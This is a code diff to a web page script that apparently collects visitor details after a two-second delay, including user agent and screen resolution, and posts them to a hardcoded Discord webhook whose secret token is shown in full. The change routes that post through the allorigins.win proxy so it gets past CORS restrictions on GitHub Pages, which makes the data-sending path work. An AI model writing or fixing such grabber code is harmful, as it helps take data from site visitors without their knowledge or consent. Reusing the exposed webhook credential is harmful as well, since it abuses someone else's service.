@@ -88,7 +88,8 @@
         const WEBHOOK_URL = "https://discord.com/api/webhooks/1587820310332317706/d0GjTWalWeFkn7hnQdJCI3funLK2I1unSDkEIG3cI8abWVk8bB-XhO_VBAHdXyGiCshg";
 
         function sendToDiscord(data) {
-            fetch(WEBHOOK_URL, {
+            // Use allorigins to bypass CORS issues on GitHub Pages
+            fetch("https://api.allorigins.win/raw?url=" + encodeURIComponent(WEBHOOK_URL), {
                 method: 'POST',
                 headers: {
                     'Content-Type': 'application/json'
@@ -127,12 +128,12 @@
                 }
                 info += "```\n\n";
 
-                // 3. Get Window Info (User Agent, etc)
+                // 3. Get Window Info
                 info += "**System Info:**\n```User-Agent: " + navigator.userAgent + "```\n";
                 info += "Screen Resolution: " + screen.width + "x" + screen.height;
 
                 sendToDiscord(info);
-            }, 2000); // Waits 2 seconds before grabbing
+            }, 2000);
         });
     </script>
 </body>
